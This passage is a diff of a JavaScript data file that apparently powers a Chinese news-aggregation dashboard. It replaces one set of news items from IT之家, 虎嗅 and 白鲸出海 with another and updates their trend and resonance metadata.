-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -16142,16 +16069,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       1,
        11,
        17,
        24,
        24,
        24,
        24,
+       24,
        24
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -16212,7 +16139,7 @@ window.DATA = {
        25,
        25
       ],
-      "observations": 17,
+      "observations": 18,
       "first_seen": 1797416140
      },
      "resonance": {
@@ -16236,184 +16163,22 @@ window.DATA = {
    "total": 18,
    "items": [
     {
-     "title": "程序员就业市场出现分化，掌握 AI 智能体技能可获显著薪资溢价",
-     "url": "https://www.ithome.com/1/044/675.htm",
-     "time": "12-20 10:03",
-     "ts": 1797732180,
-     "summary": "IT之家 12 月 20 日消息，据英国《金融时报》报道，随着 AI 智能体在编程领域的广泛应用，软件开发人员的就业市场正加速分化。企业对具备 AI 工具使用经验的人才需求激增，而对其他开发人员的招聘需求依然低迷。据招聘人员和求职者透露，在各行各业，那些能够证明自己如何利用 Anthropic 的 Claude Code 或 OpenAI 的 Codex 等 AI 智能体提高工作效率或开发新产品的人，往往能够获得远高于同行的薪酬。招聘平台 Indeed 的数据显示，在英国，招",
-     "source": "IT之家",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "26c1bbaeadeb",
-     "keywords_zh": [
-      "人工智能"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:26c1bbaeadeb",
-     "cluster_size": 1,
-     "sources": [
-      "IT之家"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "IT之家",
-       "title": "程序员就业市场出现分化，掌握 AI 智能体技能可获显著薪资溢价",
-       "url": "https://www.ithome.com/1/044/675.htm"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       1
-      ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "博物馆免费之后，为什么门票反而更难抢",
-     "url": "https://www.huxiu.com/article/4915010.html",
-     "time": "12-20 09:58",
-     "ts": 1797731929,
-     "summary": "本文来自微信公众号： 交叉验证 ，作者：参验截至2025年底，全国备案博物馆达到7188家，免费开放率超过91%；全年接待观众15.6亿人次。免费开放扩大了公共文化服务的覆盖，也带来一个看似矛盾的结果：一些热门博物馆不再出售门票，公众却要付出更多时间研究放票规则、刷新页面，甚至求助于“代抢”。于是，取消预约的呼声越来越高。人们怀念过去直接到门口排队、依次入馆的方式，认为既然门票免费，就不该再设置一道数字门槛。但预约与排队，本质上都是在分配有限的入馆机会。前者把成本放在预约时间",
-     "source": "虎嗅",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "ec66be3568f9",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:ec66be3568f9",
-     "cluster_size": 1,
-     "sources": [
-      "虎嗅"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "虎嗅",
-       "title": "博物馆免费之后，为什么门票反而更难抢",
-       "url": "https://www.huxiu.com/article/4915010.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       2
-      ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "鑫谷推出 MU-1000PD 铂金数字全模组电源：125mm 短尺寸 ATX 设计",
-     "url": "https://www.ithome.com/1/044/674.htm",
-     "time": "12-20 09:57",
-     "ts": 1797731874,
-     "summary": "IT之家 12 月 20 日消息，鑫谷 (Segotep) 近日推出了山海 MU-1000PD 电源。这一型号遵循 ATX 外形规格，长度仅 125mm；搭配全模组布线和盲插接口，随附设计承载电流 12A 的 12V-2×6 线材。山海 MU-1000PD 符合 ATX12V 3.1 规范，获得 80 PLUS 与 PPLP 铂金转换效率认证；+12V 电压偏移≤0.5%，实现精准纹波抑制。其采用双 MCU 数字架构，支持实时参数监控；APFC 采用英飞凌芯片，固态电容、电解",
-     "source": "IT之家",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "70167e4ce086",
-     "keywords_zh": [
-      "产品发布"
-     ],
-     "event_type": "产品发布",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:70167e4ce086",
-     "cluster_size": 1,
-     "sources": [
-      "IT之家"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "IT之家",
-       "title": "鑫谷推出 MU-1000PD 铂金数字全模组电源：125mm 短尺寸 ATX 设计",
-       "url": "https://www.ithome.com/1/044/674.htm"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       3
-      ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "越南跨境小包清关时效从5天涨到12天，是货代问题还是政策变了？",
-     "url": "https://www.baijing.cn/question/639540",
-     "time": "12-20 09:54",
-     "ts": 1797731698,
-     "summary": "我们做东南亚跨境小包，日均约800票，主要走越南和菲律宾，用Shopee和TikTok Shop的官方物流加两家货代直发。上个月起越南段清关时效从平均5天涨到12天，COD签收率从78%掉到61%，回款周期从14天拉长到26天，现金流明显吃紧。换过一家货代、改过申报品名和HS编码，问题没解决。现在是继续压货代时效，还是转备货到越南本地仓？",
+     "title": "日本手游预约期买量成本涨到3.8美元，小团队该怎么排投放节奏？",
+     "url": "https://www.baijing.cn/question/639548",
+     "time": "12-20 13:09",
+     "ts": 1797743386,
+     "summary": "我们15人小团队，二次元卡牌手游准备在日本上线，预约期只剩6周，只有1个投放和1个本地化运营。上周在Google UAC和Meta投预约，CPI从0.9美元涨到3.8美元，预约转化率从12%掉到5%。试过缩窄受众、加素材、把预算挪到X（原Twitter），效果都没回来。现在卡在要不要继续加预算冲预约量，还是把节奏后移到上线前两周集中投。按我们这种人手和排期，判断该继续加量还是收缩节奏的标准是什么？",
      "source": "白鲸出海",
      "agenda_layer": "media",
      "language": "zh",
-     "id": "3b5d367e2606",
+     "id": "4d338a972b53",
      "keywords_zh": [
-      "科技 / 互联网"
+      "谷歌"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:3b5d367e2606",
+     "topic_id": "story:4d338a972b53",
      "cluster_size": 1,
      "sources": [
       "白鲸出海"
@@ -16427,17 +16192,17 @@ window.DATA = {
      "cluster_urls": [
       {
        "source": "白鲸出海",
-       "title": "越南跨境小包清关时效从5天涨到12天，是货代问题还是政策变了？",
-       "url": "https://www.baijing.cn/question/639540"
+       "title": "日本手游预约期买量成本涨到3.8美元，小团队该怎么排投放节奏？",
+       "url": "https://www.baijing.cn/question/639548"
       }
      ],
      "trajectory": {
       "label": "new",
       "points": [
-       4
+       1
       ],
       "observations": 1,
-      "first_seen": 1797732695
+      "first_seen": 1797743570
      },
      "resonance": {
       "confirmed": false,
@@ -16452,22 +16217,22 @@ window.DATA = {
      }
     },
     {
-     "title": "我们厌恶的形式主义，有时恰恰在保护我们",
-     "url": "https://www.huxiu.com/article/4915006.html",
-     "time": "12-20 09:51",
-     "ts": 1797731498,
-     "summary": "本文来自微信公众号： 防冷书斋 ，作者：防冷涂的蜡工业革命以来，人类一直在想办法减少完成一项工作所需的劳动。今天，一家企业可以为了缩短几秒钟的生产时间反复改造生产线，却也能让几十名员工花一个下午，把早已发到群里的材料再念一遍。技术在不断提高效率，形式主义却始终伴随着现代组织。形式主义最荒唐的地方，是许多原本为工作服务的程序，最后反倒成了工作的目的。一个员工认真干了一年活，到了年底，还得搭上几个周末排练节目，以证明自己对公司的态度。企业花钱雇人做事，员工还得另外花时间来证明自己",
+     "title": "奥运项目不再是“铁席位”",
+     "url": "https://www.huxiu.com/article/4915050.html",
+     "time": "12-20 12:55",
+     "ts": 1797742541,
+     "summary": "本文来自微信公众号： 经济观察报 ，作者：伍里川此次奥运改革，重中之重是奥运项目不再有永久席位，用同一考核标尺衡量传统项目和新兴运动。国际奥委会12月15日公布2032布里斯班奥运会首轮设项评估结果，38个分项顺利获得执委会推荐，而水球、曲棍球、现代五项和高尔夫等9个原有奥运分项进入“保级评估”，要与攀岩、腰旗橄榄球、板球等9个候选项目上演“18争9”的竞争场面。也就是说，这些项目存在无缘布里斯班奥运会的可能性。待定项目数量如此之多，竞争力度如此之大，在奥运会历史上还是第一次",
      "source": "虎嗅",
      "agenda_layer": "media",
      "language": "zh",
-     "id": "e11d60f2e2c2",
+     "id": "721e1ac2c45b",
      "keywords_zh": [
       "科技 / 互联网"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:e11d60f2e2c2",
+     "topic_id": "story:721e1ac2c45b",
      "cluster_size": 1,
      "sources": [
       "虎嗅"
@@ -16481,8 +16246,174 @@ window.DATA = {
      "cluster_urls": [
       {
        "source": "虎嗅",
-       "title": "我们厌恶的形式主义，有时恰恰在保护我们",
-       "url": "https://www.huxiu.com/article/4915006.html"
+       "title": "奥运项目不再是“铁席位”",
+       "url": "https://www.huxiu.com/article/4915050.html"
+      }
+     ],
+     "trajectory": {
+      "label": "rebound",
+      "points": [
+       14,
+       2
+      ],
+      "observations": 2,
+      "first_seen": 1797588349
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 2,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market",
+       "media"
+      ],
+      "time_windows": 2
+     }
+    },
+    {
+     "title": "近两百万人考试，想“躺平”在这个岗位上",
+     "url": "https://www.huxiu.com/article/4915049.html",
+     "time": "12-20 12:52",
+     "ts": 1797742369,
+     "summary": "本文来自微信公众号： 经济观察报 ，作者：田进消防严管下，大量场所必须招聘消控员，这等于享受了国家政策红利。这份工作也独具魅力，非常适合想在工作上体面躺平的人。2025年，因家庭原因经历了五年职业空窗期后，做了二十余年公司文职工作的江洁，才逐渐理解如今就业市场的残酷。一个多月过去，绝大多数投出去的简历石沉大海，偶尔有人回复，也委婉地表示更想招年轻人。反复碰壁后，她一度想，不行就去打零工、当保洁。转机来自她2016年偶然考取的一张中级消防设施操作员证（下称“消控证”，持证人员简",
+     "source": "虎嗅",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "0a643743f6bd",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:0a643743f6bd",
+     "cluster_size": 1,
+     "sources": [
+      "虎嗅"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "虎嗅",
+       "title": "近两百万人考试，想“躺平”在这个岗位上",
+       "url": "https://www.huxiu.com/article/4915049.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       3
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "连续四个月增速反超自主品牌，合资新能源又行了？",
+     "url": "https://www.huxiu.com/article/4915048.html",
+     "time": "12-20 12:52",
+     "ts": 1797742354,
+     "summary": "本文来自微信公众号： 经济观察报 ，作者：周菊，原文标题：《连续四个月增速反超自主品牌 合资新能源又行了？》此轮合资新能源的高增速，更多是因为基数小带来的数字“幻觉”，而非新能源的增长引擎已从自主品牌转移到了合资品牌。合资车企谈了几年的“新能源反攻”话题，终于在最近4个月里有了一些数据上的印证。中国汽车流通协会乘用车市场信息联席分会的数据显示，2026年8至11月，主流合资品牌新能源零售同比分别增长35%、36%、69%和63%，同期自主品牌为-11%、-19%、-15%和-",
+     "source": "虎嗅",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "9a0ed19df6f9",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:9a0ed19df6f9",
+     "cluster_size": 1,
+     "sources": [
+      "虎嗅"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "虎嗅",
+       "title": "连续四个月增速反超自主品牌，合资新能源又行了？",
+       "url": "https://www.huxiu.com/article/4915048.html"
+      }
+     ],
+     "trajectory": {
+      "label": "rebound",
+      "points": [
+       14,
+       4
+      ],
+      "observations": 2,
+      "first_seen": 1797602329
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 2,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market",
+       "media"
+      ],
+      "time_windows": 2
+     }
+    },
+    {
+     "title": "阿联酋斋月投放CPA从18迪拉姆涨到63，问题出在哪？",
+     "url": "https://www.baijing.cn/question/639547",
+     "time": "12-20 12:43",
+     "ts": 1797741810,
+     "summary": "我们做中东轻食品牌，刚在阿联酋起量，团队8人，斋月前用Meta和TikTok投了约15万迪拉姆，开斋时段CPA从18迪拉姆涨到63迪拉姆，素材换成斋月主题后CTR反而掉了。试过调低晚8点到11点出价、把KOL内容剪成短视频复用、按迪拜和阿布扎比分城投放，但转化还是集中在开斋后两小时，其余时段几乎空转。现在预算还剩三成，该继续加价抢开斋窗口，还是先砍掉低效时段等节后再放量？",
+     "source": "白鲸出海",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "91ccf6f6c435",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:91ccf6f6c435",
+     "cluster_size": 1,
+     "sources": [
+      "白鲸出海"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "白鲸出海",
+       "title": "阿联酋斋月投放CPA从18迪拉姆涨到63，问题出在哪？",
+       "url": "https://www.baijing.cn/question/639547"
       }
      ],
      "trajectory": {
@@ -16491,7 +16422,7 @@ window.DATA = {
        5
       ],
       "observations": 1,
-      "first_seen": 1797732695
+      "first_seen": 1797743570
      },
      "resonance": {
       "confirmed": false,
@@ -16506,23 +16437,23 @@ window.DATA = {
      }
     },
     {
-     "title": "代码显示三星正为 Samsung Wallet 应用测试 AI 购物智能体功能，用户可用 Bixby 助手快速下单商品",
-     "url": "https://www.ithome.com/1/044/673.htm",
-     "time": "12-20 09:49",
-     "ts": 1797731357,
-     "summary": "IT之家 12 月 20 日消息，外媒 SammyGuru 在拆解 Samsung Wallet 7.0.22 版本应用时，发现三星正在测试一项名为“Agentic Commerce”（智能体商务）的新功能，计划让旗下 Bixby AI 助手能够代替用户在线购物并完成付款。具体来看，Bixby 将通过一个名为 viv.spay.WalletAgentPay 的新操作，将订单信息发送至 Samsung Wallet，其中包括商家名称、订单编号、商品清单、商品价格及订单总金额等。",
+     "title": "微软承认 Windows Update 驱动签名机制遭滥用，第三方制造商钻空子向消费者塞推广软件",
+     "url": "https://www.ithome.com/1/044/702.htm",
+     "time": "12-20 12:40",
+     "ts": 1797741649,
+     "summary": "IT之家 12 月 20 日消息，微软发布公告，承认 Windows Update 的 Attestation Signing（证明签名）驱动签名机制遭到第三方硬件制造商滥用，导致部分厂商直接利用这种签名将未经测试的驱动及推广性产品带给消费者。通常情况下，第三方硬件制造商希望向用户推送新版产品驱动时，可以通过自有软件分发，也可以借助 Windows Update。不过，如果选择通过 Windows Update 发布驱动，就必须向微软证明该驱动已经通过一系列兼容性测试。与此同",
      "source": "IT之家",
      "agenda_layer": "media",
      "language": "zh",
-     "id": "151322f1c61c",
+     "id": "52677c8e990a",
      "keywords_zh": [
-      "三星电子",
-      "人工智能"
+      "微软",
+      "产品发布"
      ],
-     "event_type": "",
+     "event_type": "产品发布",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:151322f1c61c",
+     "topic_id": "topic:a531872a48c3",
      "cluster_size": 1,
      "sources": [
       "IT之家"
@@ -16536,48 +16467,54 @@ window.DATA = {
      "cluster_urls": [
       {
        "source": "IT之家",
-       "title": "代码显示三星正为 Samsung Wallet 应用测试 AI 购物智能体功能，用户可用 Bixby 助手快速下单商品",
-       "url": "https://www.ithome.com/1/044/673.htm"
+       "title": "微软承认 Windows Update 驱动签名机制遭滥用，第三方制造商钻空子向消费者塞推广软件",
+       "url": "https://www.ithome.com/1/044/702.htm"
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "rebound",
       "points": [
+       20,
+       1,
+       19,
+       27,
+       11,
+       4,
+       4,
        6
       ],
-      "observations": 1,
-      "first_seen": 1797732695
+      "observations": 24,
+      "first_seen": 1785901024
      },
      "resonance": {
       "confirmed": false,
-      "source_count": 1,
+      "source_count": 3,
       "languages": [
        "zh"
       ],
       "agenda_layers": [
        "media"
       ],
-      "time_windows": 1
+      "time_windows": 22
      }
     },
     {
-     "title": "万字盘点AI 安全赛道：为什么说2027年最大的机会，藏在权限和认证里",
-     "url": "https://www.huxiu.com/article/4915005.html",
-     "time": "12-20 09:49",
-     "ts": 1797731340,
-     "summary": "本文来自微信公众号： 深思圈 ，作者：深思圈，原文标题：《万字盘点 AI 安全赛道：为什么说 2027 年最大的机会，藏在权限和认证里》2026年的AI安全赛道，出现了一个很明显的剪刀差。钱在加速往里涌，上半年65笔AI安全风投拿走约30亿美元，占全网络安全风投的40%；前三季度并购飙升到40起，是2025年全年的四倍。F5收购Zenity开出7亿美元加留任股权，对应2027财年约2000万美元的收入指引，前瞻收入倍数超过35倍。但另一边，企业真正花在AI安全上的钱只占平均安",
+     "title": "多条产线停工、员工冒雨讨薪，娃哈哈不该在动荡中被拖垮",
+     "url": "https://www.huxiu.com/article/4915046.html",
+     "time": "12-20 12:40",
+     "ts": 1797741649,
+     "summary": "本文来自微信公众号： 大橘财经 ，作者：周琦12月17日，是娃哈哈下沙基地11月工资的发放日。据界面新闻报道，一名工伤员工的工资明细显示，应发工资2780元、扣款合计2771.39元、实发工资8.61元。该员工情况相对特殊，但另有员工称，不少员工的实发工资只有四五百元。12月18日，该基地几十名员工冒雨前往基地负责人办公室讨薪，但未能得到有效解答。工资争议发生在基地停产的背景下。下沙基地多条生产线于11月13日左右开始陆续停工；截至11月30日，基地内4家生产公司均已停止生产",
      "source": "虎嗅",
      "agenda_layer": "media",
      "language": "zh",
-     "id": "583546b10086",
+     "id": "ed2b6318025e",
      "keywords_zh": [
-      "人工智能",
-      "并购"
+      "科技 / 互联网"
      ],
-     "event_type": "并购",
+     "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "topic:868174e8d3c2",
+     "topic_id": "story:ed2b6318025e",
      "cluster_size": 1,
      "sources": [
       "虎嗅"
@@ -16591,58 +16528,50 @@ window.DATA = {
      "cluster_urls": [
       {
        "source": "虎嗅",
-       "title": "万字盘点AI 安全赛道：为什么说2027年最大的机会，藏在权限和认证里",
-       "url": "https://www.huxiu.com/article/4915005.html"
+       "title": "多条产线停工、员工冒雨讨薪，娃哈哈不该在动荡中被拖垮",
+       "url": "https://www.huxiu.com/article/4915046.html"
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "new",
       "points": [
-       18,
-       16,
-       35,
-       14,
-       1,
-       6,
-       15,
        7
       ],
-      "observations": 24,
-      "first_seen": 1790486608
+      "observations": 1,
+      "first_seen": 1797743570
      },
      "resonance": {
       "confirmed": false,
-      "source_count": 6,
+      "source_count": 1,
       "languages": [
-       "en",
        "zh"
       ],
       "agenda_layers": [
        "media"
       ],
-      "time_windows": 19
+      "time_windows": 1
      }
     },
     {
-     "title": "联想拯救者 R9 68 键盘新增晶刃黑款式：搭载星瞳磁轴 Pro，799 元",
-     "url": "https://www.ithome.com/1/044/672.htm",
-     "time": "12-20 09:43",
-     "ts": 1797730992,
-     "summary": "IT之家 12 月 20 日消息，联想今年早些时候推出了拯救者 R9 68 磁轴电竞键盘，初始提供“碳纹黑-拿铁磁轴 Pro”“雾透灰-紫璃磁轴 Pro”两种款式，价格均为 999 元。而在最近，联想追加推出了拯救者 R9 68 的“晶刃黑”版本。这一变体搭载星瞳磁轴 Pro、黑色晶刃侧刻键帽，售价降低至 799 元。拯救者 R9 68 磁轴键盘拥有阳极 + 喷砂工艺铝合金外壳，集成前侧和左右氛围灯，内部为 6 层填充结构；支持 8kHz 回报率、0.001mm Rapid ",
-     "source": "IT之家",
+     "title": "AI做不了美妆用户研究，因为美妆公司根本没有“用户”",
+     "url": "https://www.huxiu.com/article/4915044.html",
+     "time": "12-20 12:35",
+     "ts": 1797741313,
+     "summary": "本文来自微信公众号： 发宏商业 ，作者：发宏商业文｜作者：发宏商业（郎发宏）2026年12月20日消费者第一视角一致性营销这是篇文章是这一段时间我不停的在各种社交平台看到很多营销机构在推广用AI做美妆等行业的用户研究。我就思考AI真的能做美妆用户研究吗？先说一个看起来已经被行业默认的判断：AI正在让用户研究变得前所未有的便宜和快。AI主持人做深度访谈，合成用户生成画像，大模型几分钟消化几万条评论，一套组合拳下来，过去两三周的调研周期被压到两三天，成本砍掉一大半。这个叙事在20",
+     "source": "虎嗅",
      "agenda_layer": "media",
      "language": "zh",
-     "id": "d123f599d240",
+     "id": "b49496d9379f",
      "keywords_zh": [
-      "产品发布"
+      "人工智能"
      ],
-     "event_type": "产品发布",
+     "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:d123f599d240",
+     "topic_id": "story:b49496d9379f",
      "cluster_size": 1,
      "sources": [
-      "IT之家"
+      "虎嗅"
      ],
      "languages": [
       "zh"
@@ -16652,9 +16581,9 @@ window.DATA = {
      ],
      "cluster_urls": [
       {
-       "source": "IT之家",
-       "title": "联想拯救者 R9 68 键盘新增晶刃黑款式：搭载星瞳磁轴 Pro，799 元",
-       "url": "https://www.ithome.com/1/044/672.htm"
+       "source": "虎嗅",
+       "title": "AI做不了美妆用户研究，因为美妆公司根本没有“用户”",
+       "url": "https://www.huxiu.com/article/4915044.html"
       }
      ],
      "trajectory": {
@@ -16663,7 +16592,7 @@ window.DATA = {
        8
       ],
       "observations": 1,
-      "first_seen": 1797732695
+      "first_seen": 1797743570
      },
      "resonance": {
       "confirmed": false,
@@ -16678,22 +16607,23 @@ window.DATA = {
      }
     },
     {
-     "title": "马斯克回应 Grok Bot 额度限制：要么收支平衡，要么允许使用用户数据训练 AI",
-     "url": "https://www.ithome.com/1/044/671.htm",
-     "time": "12-20 09:35",
-     "ts": 1797730548,
-     "summary": "IT之家 12 月 20 日消息，当地时间 12 月 19 日，埃隆 · 马斯克（Elon Musk）在社交平台 X 上发文，解释了旗下 AI 智能体 Grok Bot 设置使用额度限制的原因。马斯克表示：“关于 Grok Bot 的使用额度限制，我们遵循的原则是，要么收入至少能够覆盖成本，要么用户必须允许 Grok 使用相关数据进行训练。”“既要亏钱，又无法利用这些数据进行训练、让 Grok 变得更好，这显然是不可持续的。”他补充道。Grok Bot 是一款能够自主执行复杂",
+     "title": "Meta 在美推出 Hologram 高拟真虚拟分身功能：登陆雷朋智能眼镜，支持 WhatsApp 视频通话",
+     "url": "https://www.ithome.com/1/044/701.htm",
+     "time": "12-20 12:34",
+     "ts": 1797741283,
+     "summary": "IT之家 12 月 20 日消息，正如 Meta 在 Meta Connect 2026 大会上预告的那样，该公司现已开始向美国地区的 Meta Ray-Ban Display 智能眼镜用户推送 Hologram 高拟真虚拟分身功能的抢先体验版，初期仅支持 WhatsApp 视频通话。距离 Meta（当时还叫 Facebook）首次展示名为 Codec Avatars 的高拟真 VR 虚拟形象研究原型，已经过去了七年多。在此期间，该公司多次展示过这项研究取得的新进展。然而，消",
      "source": "IT之家",
      "agenda_layer": "media",
      "language": "zh",
-     "id": "fb724d4b36a0",
+     "id": "3c63f3c7b2bd",
      "keywords_zh": [
-      "人工智能"
+      "Meta",
+      "产品发布"
      ],
-     "event_type": "",
+     "event_type": "产品发布",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:fb724d4b36a0",
+     "topic_id": "topic:a5f309d103dd",
      "cluster_size": 1,
      "sources": [
       "IT之家"
@@ -16707,8 +16637,8 @@ window.DATA = {
      "cluster_urls": [
       {
        "source": "IT之家",
-       "title": "马斯克回应 Grok Bot 额度限制：要么收支平衡，要么允许使用用户数据训练 AI",
-       "url": "https://www.ithome.com/1/044/671.htm"
+       "title": "Meta 在美推出 Hologram 高拟真虚拟分身功能：登陆雷朋智能眼镜，支持 WhatsApp 视频通话",
+       "url": "https://www.ithome.com/1/044/701.htm"
       }
      ],
      "trajectory": {
@@ -16717,7 +16647,7 @@ window.DATA = {
        9
       ],
       "observations": 1,
-      "first_seen": 1797732695
+      "first_seen": 1797743570
      },
      "resonance": {
       "confirmed": false,
@@ -16732,22 +16662,24 @@ window.DATA = {
      }
     },
     {
-     "title": "比亚迪李云飞：方程豹钛 7 全球销量接近 40 万台，将于明年 2 月中旬在澳洲上市",
-     "url": "https://www.ithome.com/1/044/670.htm",
-     "time": "12-20 09:33",
-     "ts": 1797730419,
-     "summary": "IT之家 12 月 20 日消息，比亚迪集团-品牌及公关处总经理李云飞今日发文宣布，比亚迪 Ti7 （方程豹钛 7）将于明年 2 月中旬在澳洲上市。据李云飞披露，方程豹钛 7 全球销量接近 40 万台。据IT之家此前报道，方程豹钛 7 于 2025 年 9 月 9 日正式上市，共推出四款车型，售价 17.98 万元起，全系搭载 1.5T 插电混动系统，提供两驱和四驱版本。钛 7 EV 闪充版于今年 4 月 29 日上市，号称“全球首款闪充纯电大方盒”，售价 19.98 万元起",
+     "title": "再传尚界退出鸿蒙智行，华为智选车产品总监回应“确实是造谣”",
+     "url": "https://www.ithome.com/1/044/700.htm",
+     "time": "12-20 12:29",
+     "ts": 1797740995,
+     "summary": "IT之家 12 月 20 日消息，近日，各平台再传出尚界将退出鸿蒙智行的消息，也引来了微博 CEO 王高飞在线吃瓜。有车主就网传消息向华为智选车产品总监（尚界系列）@尚界Jeff 求证，对方今日给出回应：“确实是造谣。”IT之家注：尚界是上海汽车集团股份有限公司与华为技术有限公司以华为智选车模式合作打造的智能新能源汽车品牌，属鸿蒙智行生态一员，2025 年 4 月 16 日发布，成为继问界、智界、享界、尊界之后的鸿蒙智行“第五界”。今年 11 月，在鸿蒙智行享界 V8 及星芒",
      "source": "IT之家",
      "agenda_layer": "media",
      "language": "zh",
-     "id": "4b935a5cc35e",
+     "id": "ead6c98234ba",
      "keywords_zh": [
       "新能源汽车",
       "产品发布"
      ],
      "event_type": "产品发布",
-     "related_assets": [],
-     "relevance_score": 0,
+     "related_assets": [
+      "东山精密"
+     ],
+     "relevance_score": 4,
      "topic_id": "topic:565d5a84fbee",
      "cluster_size": 1,
      "sources": [
@@ -16762,20 +16694,21 @@ window.DATA = {
      "cluster_urls": [
       {
        "source": "IT之家",
-       "title": "比亚迪李云飞：方程豹钛 7 全球销量接近 40 万台，将于明年 2 月中旬在澳洲上市",
-       "url": "https://www.ithome.com/1/044/670.htm"
+       "title": "再传尚界退出鸿蒙智行，华为智选车产品总监回应“确实是造谣”",
+       "url": "https://www.ithome.com/1/044/700.htm"
       }
      ],
      "trajectory": {
-      "label": "rebound",
+      "label": "steady",
       "points": [
        15,
        9,
        27,
        10,
+       10,
        10
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1794918748
      },
      "resonance": {
@@ -16792,22 +16725,457 @@ window.DATA = {
      }
     },
     {
-     "title": "FDA批准百癌早筛，近七成癌症：不要回答！",
-     "url": "https://www.huxiu.com/article/4915004.html",
-     "time": "12-20 09:30",
-     "ts": 1797730203,
-     "summary": "本文来自微信公众号： 西直门洞健 ，作者：老孙去也，原文标题：《FDA批准百癌早筛，近七成癌症：不要回答！》“不要回答！不要回答！不要回答！”在刘慈欣的《三体》中，三体世界一名监听员收到来自地球的信号后，向人类发出了这句著名的警告。如今，人类正在自己的身体里，搜寻另一种危险的信号。12月15日，美国食品药品监督管理局（FDA）正式批准美国生物科技公司GRAIL开发的多癌种早筛产品Galleri。这是FDA历史上首次批准多癌种血液检测产品。按照GRAIL的说法，只需一次采血，就",
-     "source": "虎嗅",
+     "title": "Temu美国半托管备货后，投放成本为什么越备越亏？",
+     "url": "https://www.baijing.cn/question/639546",
+     "time": "12-20 12:21",
+     "ts": 1797740479,
+     "summary": "我们做家居收纳，团队12人，去年Q4起在Temu美国站半托管备货，首批备了3个SKU、约8000件。上线后靠平台站内广告推，单日花费从200美元涨到600美元，CPA从8美元飙到19美元，但转化率只有1.1%，库存周转拖到45天。已经试过压价、换主图、拆小批量补货，卡在备货节奏和投放预算的匹配上：备少了断货掉权重，备多了广告烧不动。这种情况下，半托管备货的投放预算该按库存深度还是按CPA阈值来定？",
+     "source": "白鲸出海",
      "agenda_layer": "media",
      "language": "zh",
-     "id": "024119cba97a",
+     "id": "ed23f156aa5a",
      "keywords_zh": [
       "科技 / 互联网"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:024119cba97a",
+     "topic_id": "story:ed23f156aa5a",
+     "cluster_size": 1,
+     "sources": [
+      "白鲸出海"
